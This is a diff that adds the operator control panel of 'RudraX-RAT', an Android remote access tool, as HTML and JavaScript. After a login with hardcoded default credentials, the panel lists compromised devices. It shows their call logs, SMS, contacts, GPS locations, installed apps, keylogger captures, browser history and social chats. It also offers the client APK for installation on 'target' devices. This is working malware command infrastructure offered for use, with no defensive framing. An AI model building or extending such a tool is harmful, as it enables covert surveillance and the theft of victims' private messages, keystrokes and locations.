@@ -1,0 +1,586 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>RudraX-RAT | Control Panel</title>
+  <script src="/socket.io/socket.io.js"></script>
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&family=JetBrains+Mono:wght@400;500&display=swap" rel="stylesheet">
+  <style>
+    :root {
+      --bg: #0a0e1a;
+      --bg2: #111629;
+      --card: #161b2e;
+      --card2: #1c2340;
+      --border: #252d4a;
+      --accent: #00d9ff;
+      --accent2: #7c3aed;
+      --green: #00ff88;
+      --red: #ff4757;
+      --orange: #ffa502;
+      --text: #e4e8f5;
+      --muted: #7a8499;
+      --glow: 0 0 20px rgba(0,217,255,0.15);
+    }
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+    body { font-family: 'Inter', sans-serif; background: var(--bg); color: var(--text); min-height: 100vh; }
+    .mono { font-family: 'JetBrains Mono', monospace; }
+
+    /* ===== LOGIN ===== */
+    .login-wrap { min-height: 100vh; display: flex; align-items: center; justify-content: center; background: radial-gradient(ellipse at top, #131b3a 0%, var(--bg) 60%); }
+    .login-box { width: 400px; background: var(--card); border: 1px solid var(--border); border-radius: 16px; padding: 40px; box-shadow: var(--glow); }
+    .login-logo { text-align: center; margin-bottom: 30px; }
+    .login-logo .icon { width: 60px; height: 60px; background: linear-gradient(135deg, var(--accent), var(--accent2)); border-radius: 14px; display: inline-flex; align-items: center; justify-content: center; font-size: 28px; margin-bottom: 12px; }
+    .login-logo h1 { font-size: 22px; font-weight: 800; letter-spacing: -0.5px; }
+    .login-logo h1 span { color: var(--accent); }
+    .login-logo p { color: var(--muted); font-size: 13px; margin-top: 4px; }
+    .field { margin-bottom: 16px; }
+    .field label { display: block; font-size: 12px; font-weight: 600; color: var(--muted); margin-bottom: 6px; text-transform: uppercase; letter-spacing: 0.5px; }
+    .field input { width: 100%; padding: 13px 15px; background: var(--bg2); border: 1px solid var(--border); border-radius: 10px; color: var(--text); font-size: 14px; font-family: inherit; transition: all 0.2s; }
+    .field input:focus { outline: none; border-color: var(--accent); box-shadow: 0 0 0 3px rgba(0,217,255,0.1); }
+    .btn { width: 100%; padding: 13px; background: linear-gradient(135deg, var(--accent), #0099cc); border: none; border-radius: 10px; color: #04121a; font-weight: 700; font-size: 14px; cursor: pointer; font-family: inherit; transition: all 0.2s; }
+    .btn:hover { transform: translateY(-1px); box-shadow: 0 6px 20px rgba(0,217,255,0.3); }
+    .btn:active { transform: translateY(0); }
+    .login-err { color: var(--red); font-size: 13px; text-align: center; margin-top: 12px; min-height: 18px; }
+    .login-hint { text-align: center; color: var(--muted); font-size: 12px; margin-top: 20px; padding-top: 16px; border-top: 1px solid var(--border); }
+
+    /* ===== APP LAYOUT ===== */
+    .app { display: none; min-height: 100vh; }
+    .app.active { display: flex; }
+
+    /* Sidebar */
+    .sidebar { width: 240px; background: var(--bg2); border-right: 1px solid var(--border); padding: 20px 0; position: fixed; height: 100vh; overflow-y: auto; }
+    .sidebar-brand { padding: 0 20px 20px; display: flex; align-items: center; gap: 10px; border-bottom: 1px solid var(--border); margin-bottom: 16px; }
+    .sidebar-brand .icon { width: 36px; height: 36px; background: linear-gradient(135deg, var(--accent), var(--accent2)); border-radius: 9px; display: flex; align-items: center; justify-content: center; font-size: 18px; }
+    .sidebar-brand h2 { font-size: 16px; font-weight: 800; }
+    .sidebar-brand h2 span { color: var(--accent); }
+    .nav-section { padding: 0 12px; margin-bottom: 20px; }
+    .nav-label { font-size: 10px; font-weight: 700; color: var(--muted); text-transform: uppercase; letter-spacing: 1px; padding: 8px; }
+    .nav-item { display: flex; align-items: center; gap: 10px; padding: 10px 12px; border-radius: 8px; cursor: pointer; font-size: 13px; font-weight: 500; color: var(--muted); transition: all 0.15s; margin-bottom: 2px; }
+    .nav-item:hover { background: var(--card); color: var(--text); }
+    .nav-item.active { background: linear-gradient(135deg, rgba(0,217,255,0.15), rgba(124,58,237,0.1)); color: var(--accent); }
+    .nav-item .ico { width: 18px; text-align: center; }
+    .nav-item .count { margin-left: auto; background: var(--card2); padding: 2px 7px; border-radius: 10px; font-size: 11px; }
+
+    /* Main */
+    .main { flex: 1; margin-left: 240px; padding: 24px; }
+    .topbar { display: flex; justify-content: space-between; align-items: center; margin-bottom: 24px; }
+    .topbar h1 { font-size: 22px; font-weight: 800; letter-spacing: -0.5px; }
+    .topbar-right { display: flex; align-items: center; gap: 12px; }
+    .status-pill { display: flex; align-items: center; gap: 7px; background: var(--card); border: 1px solid var(--border); padding: 7px 14px; border-radius: 20px; font-size: 12px; font-weight: 600; }
+    .status-dot { width: 8px; height: 8px; border-radius: 50%; background: var(--red); }
+    .status-dot.online { background: var(--green); box-shadow: 0 0 8px var(--green); animation: pulse 2s infinite; }
+    @keyframes pulse { 0%,100% { opacity: 1; } 50% { opacity: 0.5; } }
+    .logout-btn { background: var(--card); border: 1px solid var(--border); color: var(--muted); padding: 7px 14px; border-radius: 8px; cursor: pointer; font-size: 12px; font-weight: 600; font-family: inherit; }
+    .logout-btn:hover { color: var(--red); border-color: var(--red); }
+
+    /* Stat cards */
+    .stats-grid { display: grid; grid-template-columns: repeat(auto-fit, minmax(150px, 1fr)); gap: 14px; margin-bottom: 24px; }
+    .stat-card { background: var(--card); border: 1px solid var(--border); border-radius: 12px; padding: 18px; position: relative; overflow: hidden; }
+    .stat-card::before { content: ''; position: absolute; top: 0; left: 0; width: 3px; height: 100%; background: var(--accent); }
+    .stat-card .val { font-size: 28px; font-weight: 800; letter-spacing: -1px; }
+    .stat-card .lbl { font-size: 12px; color: var(--muted); margin-top: 4px; font-weight: 500; }
+    .stat-card.c2::before { background: var(--green); }
+    .stat-card.c3::before { background: var(--accent2); }
+    .stat-card.c4::before { background: var(--orange); }
+
+    /* Panels */
+    .panel { display: none; }
+    .panel.active { display: block; }
+    .card { background: var(--card); border: 1px solid var(--border); border-radius: 12px; padding: 20px; margin-bottom: 20px; }
+    .card-head { display: flex; justify-content: space-between; align-items: center; margin-bottom: 16px; }
+    .card-head h3 { font-size: 15px; font-weight: 700; }
+    .card-head .actions { display: flex; gap: 8px; }
+    .icon-btn { background: var(--card2); border: 1px solid var(--border); color: var(--muted); width: 32px; height: 32px; border-radius: 8px; cursor: pointer; display: flex; align-items: center; justify-content: center; font-size: 14px; }
+    .icon-btn:hover { color: var(--accent); border-color: var(--accent); }
+
+    /* Device list */
+    .device-grid { display: grid; grid-template-columns: repeat(auto-fill, minmax(280px, 1fr)); gap: 14px; }
+    .device-card { background: var(--card2); border: 1px solid var(--border); border-radius: 12px; padding: 16px; cursor: pointer; transition: all 0.2s; position: relative; }
+    .device-card:hover { border-color: var(--accent); transform: translateY(-2px); }
+    .device-card.selected { border-color: var(--accent); box-shadow: var(--glow); }
+    .device-card .dev-top { display: flex; justify-content: space-between; align-items: flex-start; margin-bottom: 10px; }
+    .device-card .dev-name { font-weight: 700; font-size: 14px; }
+    .device-card .dev-model { font-size: 12px; color: var(--muted); margin-top: 2px; }
+    .device-card .dev-status { width: 10px; height: 10px; border-radius: 50%; background: var(--red); }
+    .device-card .dev-status.online { background: var(--green); box-shadow: 0 0 8px var(--green); }
+    .device-card .dev-meta { display: flex; gap: 12px; font-size: 11px; color: var(--muted); }
+    .device-card .dev-del { position: absolute; top: 12px; right: 12px; background: none; border: none; color: var(--muted); cursor: pointer; font-size: 14px; opacity: 0; transition: opacity 0.2s; }
+    .device-card:hover .dev-del { opacity: 1; }
+    .device-card .dev-del:hover { color: var(--red); }
+
+    /* Table */
+    .tbl-wrap { overflow-x: auto; border-radius: 8px; border: 1px solid var(--border); }
+    table { width: 100%; border-collapse: collapse; font-size: 13px; }
+    th { background: var(--card2); padding: 12px 14px; text-align: left; font-weight: 600; font-size: 11px; text-transform: uppercase; letter-spacing: 0.5px; color: var(--accent); position: sticky; top: 0; }
+    td { padding: 11px 14px; border-top: 1px solid var(--border); }
+    tr:hover td { background: rgba(0,217,255,0.03); }
+    .badge { display: inline-block; padding: 3px 9px; border-radius: 6px; font-size: 11px; font-weight: 600; }
+    .badge.incoming { background: rgba(0,255,136,0.15); color: var(--green); }
+    .badge.outgoing { background: rgba(0,217,255,0.15); color: var(--accent); }
+    .badge.missed { background: rgba(255,71,87,0.15); color: var(--red); }
+    .badge.inbox { background: rgba(0,255,136,0.15); color: var(--green); }
+    .badge.sent { background: rgba(0,217,255,0.15); color: var(--accent); }
+    .empty { text-align: center; padding: 40px; color: var(--muted); font-size: 13px; }
+    .empty .ico { font-size: 40px; margin-bottom: 10px; opacity: 0.3; }
+
+    /* APK section */
+    .apk-list { display: flex; flex-direction: column; gap: 10px; }
+    .apk-item { display: flex; align-items: center; justify-content: space-between; background: var(--card2); border: 1px solid var(--border); border-radius: 10px; padding: 14px 16px; }
+    .apk-item .apk-info { display: flex; align-items: center; gap: 12px; }
+    .apk-item .apk-ico { width: 40px; height: 40px; background: linear-gradient(135deg, var(--accent2), var(--accent)); border-radius: 9px; display: flex; align-items: center; justify-content: center; font-size: 18px; }
+    .apk-item .apk-name { font-weight: 600; font-size: 14px; }
+    .apk-item .apk-size { font-size: 12px; color: var(--muted); margin-top: 2px; }
+    .dl-btn { background: linear-gradient(135deg, var(--accent), #0099cc); border: none; color: #04121a; padding: 9px 18px; border-radius: 8px; font-weight: 700; font-size: 13px; cursor: pointer; font-family: inherit; text-decoration: none; display: inline-flex; align-items: center; gap: 6px; }
+    .dl-btn:hover { transform: translateY(-1px); box-shadow: 0 4px 15px rgba(0,217,255,0.3); }
+
+    /* Map placeholder */
+    .map-box { height: 300px; background: var(--card2); border: 1px solid var(--border); border-radius: 10px; display: flex; align-items: center; justify-content: center; color: var(--muted); position: relative; overflow: hidden; }
+    .map-box::before { content: ''; position: absolute; inset: 0; background: radial-gradient(circle at 30% 40%, rgba(0,217,255,0.08), transparent 50%), radial-gradient(circle at 70% 60%, rgba(124,58,237,0.08), transparent 50%); }
+
+    /* Search */
+    .search-box { position: relative; margin-bottom: 16px; }
+    .search-box input { width: 100%; padding: 11px 15px 11px 40px; background: var(--card2); border: 1px solid var(--border); border-radius: 10px; color: var(--text); font-size: 13px; font-family: inherit; }
+    .search-box input:focus { outline: none; border-color: var(--accent); }
+    .search-box .ico { position: absolute; left: 14px; top: 50%; transform: translateY(-50%); color: var(--muted); }
+
+    /* Toast */
+    .toast { position: fixed; bottom: 24px; right: 24px; background: var(--card); border: 1px solid var(--accent); border-radius: 10px; padding: 14px 20px; font-size: 13px; font-weight: 600; box-shadow: var(--glow); transform: translateY(100px); opacity: 0; transition: all 0.3s; z-index: 1000; }
+    .toast.show { transform: translateY(0); opacity: 1; }
+
+    /* Scrollbar */
+    ::-webkit-scrollbar { width: 8px; height: 8px; }
+    ::-webkit-scrollbar-track { background: var(--bg); }
+    ::-webkit-scrollbar-thumb { background: var(--border); border-radius: 4px; }
+    ::-webkit-scrollbar-thumb:hover { background: var(--accent); }
+
+    @media (max-width: 768px) {
+      .sidebar { display: none; }
+      .main { margin-left: 0; }
+      .stats-grid { grid-template-columns: repeat(2, 1fr); }
+    }
+  </style>
+</head>
+<body>
+
+<!-- LOGIN -->
+<div class="login-wrap" id="loginPage">
+  <div class="login-box">
+    <div class="login-logo">
+      <div class="icon">⚡</div>
+      <h1>Rudra<span>X</span>-RAT</h1>
+      <p>Remote Administration Tool</p>
+    </div>
+    <div class="field">
+      <label>Username</label>
+      <input type="text" id="username" placeholder="Enter username" autocomplete="username">
+    </div>
+    <div class="field">
+      <label>Password</label>
+      <input type="password" id="password" placeholder="Enter password" autocomplete="current-password">
+    </div>
+    <button class="btn" onclick="login()">Sign In</button>
+    <div class="login-err" id="loginError"></div>
+    <div class="login-hint">Default: admin / rudrax123</div>
+  </div>
+</div>
+
+<!-- APP -->
+<div class="app" id="app">
+  <!-- Sidebar -->
+  <div class="sidebar">
+    <div class="sidebar-brand">
+      <div class="icon">⚡</div>
+      <h2>Rudra<span>X</span></h2>
+    </div>
+    <div class="nav-section">
+      <div class="nav-label">Overview</div>
+      <div class="nav-item active" data-panel="dashboard"><span class="ico">📊</span> Dashboard</div>
+      <div class="nav-item" data-panel="devices"><span class="ico">📱</span> Devices <span class="count" id="navDevCount">0</span></div>
+    </div>
+    <div class="nav-section">
+      <div class="nav-label">Monitoring</div>
+      <div class="nav-item" data-panel="calls"><span class="ico">📞</span> Call Logs</div>
+      <div class="nav-item" data-panel="sms"><span class="ico">💬</span> SMS</div>
+      <div class="nav-item" data-panel="contacts"><span class="ico">👥</span> Contacts</div>
+      <div class="nav-item" data-panel="locations"><span class="ico">📍</span> GPS Locations</div>
+      <div class="nav-item" data-panel="apps"><span class="ico">📦</span> Installed Apps</div>
+      <div class="nav-item" data-panel="keylogs"><span class="ico">⌨️</span> Keylogger</div>
+      <div class="nav-item" data-panel="history"><span class="ico">🌐</span> Browser History</div>
+      <div class="nav-item" data-panel="social"><span class="ico">💬</span> Social Chats</div>
+    </div>
+    <div class="nav-section">
+      <div class="nav-label">Tools</div>
+      <div class="nav-item" data-panel="apk"><span class="ico">📥</span> APK Download</div>
+    </div>
+  </div>
+
+  <!-- Main -->
+  <div class="main">
+    <div class="topbar">
+      <h1 id="panelTitle">Dashboard</h1>
+      <div class="topbar-right">
+        <div class="status-pill">
+          <div class="status-dot" id="statusDot"></div>
+          <span id="statusText">Connecting...</span>
+        </div>
+        <button class="logout-btn" onclick="logout()">Logout</button>
+      </div>
+    </div>
+
+    <!-- Dashboard Panel -->
+    <div class="panel active" id="panel-dashboard">
+      <div class="stats-grid">
+        <div class="stat-card"><div class="val" id="stDevices">0</div><div class="lbl">Devices</div></div>
+        <div class="stat-card c2"><div class="val" id="stCalls">0</div><div class="lbl">Call Logs</div></div>
+        <div class="stat-card c3"><div class="val" id="stSms">0</div><div class="lbl">SMS</div></div>
+        <div class="stat-card c4"><div class="val" id="stContacts">0</div><div class="lbl">Contacts</div></div>
+        <div class="stat-card"><div class="val" id="stLocs">0</div><div class="lbl">Locations</div></div>
+        <div class="stat-card c2"><div class="val" id="stApps">0</div><div class="lbl">Apps</div></div>
+      </div>
+      <div class="card">
+        <div class="card-head"><h3>Connected Devices</h3></div>
+        <div class="device-grid" id="deviceGrid"></div>
+      </div>
+    </div>
+
+    <!-- Devices Panel -->
+    <div class="panel" id="panel-devices">
+      <div class="card">
+        <div class="card-head"><h3>All Devices</h3><div class="actions"><button class="icon-btn" onclick="loadDevices()" title="Refresh">↻</button></div></div>
+        <div class="device-grid" id="deviceGridFull"></div>
+      </div>
+    </div>
+
+    <!-- Data Panels (calls, sms, etc) -->
+    <div class="panel" id="panel-calls">
+      <div class="card">
+        <div class="card-head"><h3>Call Logs</h3><div class="actions"><button class="icon-btn" onclick="refreshPanel()" title="Refresh">↻</button></div></div>
+        <div class="search-box"><span class="ico">🔍</span><input type="text" placeholder="Search calls..." onkeyup="filterTable(this, 'tbl-calls')"></div>
+        <div class="tbl-wrap" id="tbl-calls"></div>
+      </div>
+    </div>
+
+    <div class="panel" id="panel-sms">
+      <div class="card">
+        <div class="card-head"><h3>SMS Messages</h3><div class="actions"><button class="icon-btn" onclick="refreshPanel()" title="Refresh">↻</button></div></div>
+        <div class="search-box"><span class="ico">🔍</span><input type="text" placeholder="Search SMS..." onkeyup="filterTable(this, 'tbl-sms')"></div>
+        <div class="tbl-wrap" id="tbl-sms"></div>
+      </div>
+    </div>
+
+    <div class="panel" id="panel-contacts">
+      <div class="card">
+        <div class="card-head"><h3>Contacts</h3><div class="actions"><button class="icon-btn" onclick="refreshPanel()" title="Refresh">↻</button></div></div>
+        <div class="search-box"><span class="ico">🔍</span><input type="text" placeholder="Search contacts..." onkeyup="filterTable(this, 'tbl-contacts')"></div>
+        <div class="tbl-wrap" id="tbl-contacts"></div>
+      </div>
+    </div>
+
+    <div class="panel" id="panel-locations">
+      <div class="card">
+        <div class="card-head"><h3>GPS Locations</h3><div class="actions"><button class="icon-btn" onclick="refreshPanel()" title="Refresh">↻</button></div></div>
+        <div class="map-box" id="mapBox">📍 Location map will appear here when GPS data is received</div>
+        <div class="tbl-wrap" id="tbl-locations" style="margin-top:16px;"></div>
+      </div>
+    </div>
+
+    <div class="panel" id="panel-apps">
+      <div class="card">
+        <div class="card-head"><h3>Installed Applications</h3><div class="actions"><button class="icon-btn" onclick="refreshPanel()" title="Refresh">↻</button></div></div>
+        <div class="search-box"><span class="ico">🔍</span><input type="text" placeholder="Search apps..." onkeyup="filterTable(this, 'tbl-apps')"></div>
+        <div class="tbl-wrap" id="tbl-apps"></div>
+      </div>
+    </div>
+
+    <div class="panel" id="panel-keylogs">
+      <div class="card">
+        <div class="card-head"><h3>Keylogger</h3><div class="actions"><button class="icon-btn" onclick="refreshPanel()" title="Refresh">↻</button></div></div>
+        <div class="search-box"><span class="ico">🔍</span><input type="text" placeholder="Search keystrokes..." onkeyup="filterTable(this, 'tbl-keylogs')"></div>
+        <div class="tbl-wrap" id="tbl-keylogs"></div>
+      </div>
+    </div>
+
+    <div class="panel" id="panel-history">
+      <div class="card">
+        <div class="card-head"><h3>Browser History</h3><div class="actions"><button class="icon-btn" onclick="refreshPanel()" title="Refresh">↻</button></div></div>
+        <div class="search-box"><span class="ico">🔍</span><input type="text" placeholder="Search history..." onkeyup="filterTable(this, 'tbl-history')"></div>
+        <div class="tbl-wrap" id="tbl-history"></div>
+      </div>
+    </div>
+
+    <div class="panel" id="panel-social">
+      <div class="card">
+        <div class="card-head"><h3>Social Media Chats</h3><div class="actions"><button class="icon-btn" onclick="refreshPanel()" title="Refresh">↻</button></div></div>
+        <div class="search-box"><span class="ico">🔍</span><input type="text" placeholder="Search chats..." onkeyup="filterTable(this, 'tbl-social')"></div>
+        <div class="tbl-wrap" id="tbl-social"></div>
+      </div>
+    </div>
+
+    <!-- APK Panel -->
+    <div class="panel" id="panel-apk">
+      <div class="card">
+        <div class="card-head">
+          <h3>📥 APK Downloads</h3>
+          <div class="actions"><button class="icon-btn" onclick="loadApks()" title="Refresh">↻</button></div>
+        </div>
+        <p style="color:var(--muted); font-size:13px; margin-bottom:16px;">Download the RudraX-RAT client APK to install on target Android devices.</p>
+        <div class="apk-list" id="apkList"></div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<div class="toast" id="toast"></div>
+
+<script>
+let token = localStorage.getItem('rudrax_token');
+let socket = null;
+let currentDevice = null;
+let currentPanel = 'dashboard';
+
+const PANEL_TITLES = {
+  dashboard: 'Dashboard', devices: 'Devices', calls: 'Call Logs', sms: 'SMS Messages',
+  contacts: 'Contacts', locations: 'GPS Locations', apps: 'Installed Apps',
+  keylogs: 'Keylogger', history: 'Browser History', social: 'Social Chats', apk: 'APK Download'
+};
+
+const PANEL_ENDPOINTS = {
+  calls: 'calls', sms: 'sms', contacts: 'contacts', locations: 'locations',
+  apps: 'apps', keylogs: 'keylogs', history: 'history', social: 'social'
+};
+
+// ===== AUTH =====
+async function login() {
+  const username = document.getElementById('username').value.trim();
+  const password = document.getElementById('password').value;
+  const errEl = document.getElementById('loginError');
+  errEl.textContent = '';
+
+  if (!username || !password) { errEl.textContent = 'Please enter username and password'; return; }
+
+  try {
+    const res = await fetch('/api/login', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ username, password })
+    });
+    const data = await res.json();
+    if (data.token) {
+      token = data.token;
+      localStorage.setItem('rudrax_token', token);
+      showApp();
+    } else {
+      errEl.textContent = data.error || 'Login failed';
+    }
+  } catch (e) {
+    errEl.textContent = 'Connection error';
+  }
+}
+
+function logout() {
+  localStorage.removeItem('rudrax_token');
+  location.reload();
+}
+
+function showApp() {
+  document.getElementById('loginPage').style.display = 'none';
+  document.getElementById('app').classList.add('active');
+  initSocket();
+  loadDevices();
+  loadStats();
+  loadApks();
+}
+
+// Enter key login
+document.getElementById('password').addEventListener('keyup', e => { if (e.key === 'Enter') login(); });
+document.getElementById('username').addEventListener('keyup', e => { if (e.key === 'Enter') document.getElementById('password').focus(); });
+
+// ===== NAV =====
+document.querySelectorAll('.nav-item').forEach(item => {
+  item.addEventListener('click', () => {
+    const panel = item.dataset.panel;
+    document.querySelectorAll('.nav-item').forEach(n => n.classList.remove('active'));
+    item.classList.add('active');
+    document.querySelectorAll('.panel').forEach(p => p.classList.remove('active'));
+    document.getElementById('panel-' + panel).classList.add('active');
+    document.getElementById('panelTitle').textContent = PANEL_TITLES[panel] || panel;
+    currentPanel = panel;
+    if (PANEL_ENDPOINTS[panel]) loadPanelData(panel);
+  });
+});
+
+// ===== SOCKET =====
+function initSocket() {
+  socket = io();
+  socket.on('connect', () => {
+    document.getElementById('statusDot').classList.add('online');
+    document.getElementById('statusText').textContent = 'Connected';
+  });
+  socket.on('disconnect', () => {
+    document.getElementById('statusDot').classList.remove('online');
+    document.getElementById('statusText').textContent = 'Disconnected';
+  });
+  socket.on('device_online', () => { loadDevices(); loadStats(); });
+  socket.on('location_update', () => { if (currentPanel === 'locations') loadPanelData('locations'); });
+}
+
+// ===== STATS =====
+async function loadStats() {
+  try {
+    const res = await fetch('/api/stats', { headers: { 'Authorization': '*** + token } } });
+    const s = await res.json();
+    document.getElementById('stDevices').textContent = s.deviceCount || 0;
+    document.getElementById('stCalls').textContent = s.callCount || 0;
+    document.getElementById('stSms').textContent = s.smsCount || 0;
+    document.getElementById('stContacts').textContent = s.contactCount || 0;
+    document.getElementById('stLocs').textContent = s.locCount || 0;
+    document.getElementById('stApps').textContent = s.appCount || 0;
+    document.getElementById('navDevCount').textContent = s.deviceCount || 0;
+  } catch (e) { console.error(e); }
+}
+
+// ===== DEVICES =====
+async function loadDevices() {
+  try {
+    const res = await fetch('/api/devices', { headers: { 'Authorization': '*** + token } } });
+    const devices = await res.json();
+    const html = devices.length ? devices.map(d => deviceCard(d)).join('') : '<div class="empty"><div class="ico">📱</div>No devices connected yet.<br>Install the APK on a device to start monitoring.</div>';
+    document.getElementById('deviceGrid').innerHTML = html;
+    document.getElementById('deviceGridFull').innerHTML = html;
+    if (devices.length && !currentDevice) selectDevice(devices[0].device_id);
+  } catch (e) { console.error(e); }
+}
+
+function deviceCard(d) {
+  const online = d.last_seen && (Date.now() - new Date(d.last_seen + 'Z').getTime() < 300000);
+  return `<div class="device-card ${currentDevice === d.device_id ? 'selected' : ''}" onclick="selectDevice('${d.device_id}')">
+    <button class="dev-del" onclick="event.stopPropagation(); deleteDevice('${d.device_id}')" title="Delete">✕</button>
+    <div class="dev-top">
+      <div><div class="dev-name">${esc(d.name || d.device_id.substring(0,8))}</div><div class="dev-model">${esc(d.model || 'Unknown')} · Android ${esc(d.android_version || '?')}</div></div>
+      <div class="dev-status ${online ? 'online' : ''}"></div>
+    </div>
+    <div class="dev-meta"><span>📡 ${esc(d.last_ip || '-')}</span><span>🕐 ${d.last_seen ? timeAgo(d.last_seen) : 'never'}</span></div>
+  </div>`;
+}
+
+function selectDevice(id) {
+  currentDevice = id;
+  document.querySelectorAll('.device-card').forEach(c => c.classList.remove('selected'));
+  loadDevices();
+  if (PANEL_ENDPOINTS[currentPanel]) loadPanelData(currentPanel);
+  toast('Device selected');
+}
+
+async function deleteDevice(id) {
+  if (!confirm('Delete this device and all its data?')) return;
+  await fetch('/api/device/' + id, { method: 'DELETE', headers: { 'Authorization': '*** + token } } });
+  if (currentDevice === id) currentDevice = null;
+  loadDevices(); loadStats();
+  toast('Device deleted');
+}
+
+// ===== PANEL DATA =====
+async function loadPanelData(panel) {
+  const endpoint = PANEL_ENDPOINTS[panel];
+  if (!endpoint) return;
+  const tblId = 'tbl-' + panel;
+  const tblEl = document.getElementById(tblId);
+  if (!tblEl) return;
+
+  if (!currentDevice) {
+    tblEl.innerHTML = '<div class="empty"><div class="ico">📱</div>Select a device first</div>';
+    return;
+  }
+
+  tblEl.innerHTML = '<div class="empty">Loading...</div>';
+  try {
+    const res = await fetch(`/api/device/${currentDevice}/${endpoint}`, { headers: { 'Authorization': '*** + token } } });
+    const data = await res.json();
+    tblEl.innerHTML = renderTable(data, panel);
+  } catch (e) {
+    tblEl.innerHTML = '<div class="empty">Error loading data</div>';
+  }
+}
+
+function renderTable(data, panel) {
+  if (!data || !data.length) return '<div class="empty"><div class="ico">📭</div>No data available</div>';
+  const skip = ['id', 'device_id', 'synced_at'];
+  const cols = Object.keys(data[0]).filter(k => !skip.includes(k));
+  let html = '<table><thead><tr>';
+  cols.forEach(c => html += `<th>${c.replace(/_/g, ' ')}</th>`);
+  html += '</tr></thead><tbody>';
+  data.forEach(row => {
+    html += '<tr>';
+    cols.forEach(c => {
+      let v = row[c];
+      if (v === null || v === undefined) v = '';
+      // Badges for type columns
+      if (c === 'type' && ['incoming','outgoing','missed','inbox','sent','draft'].includes(v)) {
+        v = `<span class="badge ${v}">${v}</span>`;
+      }
+      html += `<td>${esc(String(v))}</td>`;
+    });
+    html += '</tr>';
+  });
+  html += '</tbody></table>';
+  return html;
+}
+
+function refreshPanel() { if (PANEL_ENDPOINTS[currentPanel]) loadPanelData(currentPanel); }
+
+function filterTable(input, tblId) {
+  const filter = input.value.toLowerCase();
+  const rows = document.getElementById(tblId).querySelectorAll('tbody tr');
+  rows.forEach(r => {
+    r.style.display = r.textContent.toLowerCase().includes(filter) ? '' : 'none';
+  });
+}
+
+// ===== APK =====
+async function loadApks() {
+  try {
+    const res = await fetch('/api/apk/list');
+    const apks = await res.json();
+    const el = document.getElementById('apkList');
+    if (!apks.length) {
+      el.innerHTML = '<div class="empty"><div class="ico">📦</div>No APKs uploaded yet.<br>Upload via API: POST /api/apk/upload</div>';
+      return;
+    }
+    el.innerHTML = apks.map(a => `
+      <div class="apk-item">
+        <div class="apk-info">
+          <div class="apk-ico">📦</div>
+          <div><div class="apk-name">${esc(a.name)}</div><div class="apk-size">${formatSize(a.size)} · ${new Date(a.modified).toLocaleDateString()}</div></div>
+        </div>
+        <a class="dl-btn" href="/apk/${encodeURIComponent(a.name)}" download>⬇ Download</a>
+      </div>
+    `).join('');
+  } catch (e) { console.error(e); }
+}
+
+// ===== UTILS =====
+function esc(s) { const d = document.createElement('div'); d.textContent = s; return d.innerHTML; }
+function formatSize(b) { if (b < 1024) return b + ' B'; if (b < 1048576) return (b/1024).toFixed(1) + ' KB'; return (b/1048576).toFixed(1) + ' MB'; }
+function timeAgo(d) {
+  const s = Math.floor((Date.now() - new Date(d + 'Z').getTime()) / 1000);
+  if (s < 60) return s + 's ago';
+  if (s < 3600) return Math.floor(s/60) + 'm ago';
+  if (s < 86400) return Math.floor(s/3600) + 'h ago';
+  return Math.floor(s/86400) + 'd ago';
+}
+function toast(msg) {
+  const t = document.getElementById('toast');
+  t.textContent = msg;
+  t.classList.add('show');
+  setTimeout(() => t.classList.remove('show'), 2500);
+}
+
+// ===== INIT =====
+if (token) {
+  showApp();
+}
+</script>
+</body>
+</html>
